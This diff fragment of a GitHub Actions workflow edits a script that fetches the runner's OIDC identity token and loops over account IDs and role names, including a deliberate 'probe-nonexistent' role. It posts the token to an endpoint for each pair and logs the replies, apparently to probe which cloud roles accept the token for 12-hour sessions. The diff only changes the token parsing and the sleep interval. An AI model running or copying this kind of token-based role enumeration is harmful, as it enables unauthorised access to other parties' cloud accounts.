@@ -54,11 +54,7 @@ jobs:
           done
           echo "=== AUD2 ==="
           RESP2=$(curl -sS -m 30 -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=https%3A%2F%2Fgithub.com")
-          TOK2=$(printf '%s' "$RESP2" | python3 -c 'import sys,json
-try:
-    print(json.load(sys.stdin)["value"])
-except Exception:
-    print("")')
+          TOK2=$(printf '%s' "$RESP2" | sed -n 's/.*"value":"\([^"]*\)".*/\1/p')
           echo "TOK2_LEN=${#TOK2}"
           for role in github-actions-deploy probe-nonexistent-zz9; do
             R=$(post 626272830426 "$role" 43200 "$TOK2" "$EP")
@@ -71,7 +67,7 @@ except Exception:
             for role in $ROLES; do
               R=$(post "$acct" "$role" 43200 "$TOK" "$EP")
               echo "D ${acct} ${role} => ${R}"
-              sleep 0.9
+              sleep 0.8
             done
           done
           echo "MX_DONE"
